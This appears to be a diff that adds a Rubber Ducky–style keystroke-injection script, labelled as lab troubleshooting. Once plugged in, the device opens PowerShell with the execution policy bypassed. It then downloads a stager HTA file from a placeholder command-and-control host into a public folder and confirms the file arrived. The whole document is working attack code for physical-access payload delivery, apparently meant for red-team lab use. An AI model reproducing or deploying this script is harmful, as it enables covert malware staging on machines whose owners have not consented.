@@ -1,0 +1,18 @@
+REM Lab troubleshooting — visible PowerShell, replace LAB_C2_HOST.
+DELAY 2000
+GUI r
+DELAY 1200
+STRING powershell -NoProfile -ExecutionPolicy Bypass
+ENTER
+DELAY 4000
+STRING Write-Host 'Step 1: path'; $h='C:\Users\Public\lab-stager.hta'; $u='https://LAB_C2_HOST/payloads/stager.hta'
+ENTER
+DELAY 1000
+STRING Write-Host 'Step 2: download'; try { iwr -Uri $u -OutFile $h -UseBasicParsing -ErrorAction Stop; Write-Host 'OK' } catch { Write-Host $_.Exception.Message }
+ENTER
+DELAY 5000
+STRING if (Test-Path $h) { Get-Item $h | Format-List FullName,Length,LastWriteTime } else { Write-Host 'Missing file' }
+ENTER
+DELAY 2000
+STRING Read-Host 'Press Enter to close'
+ENTER
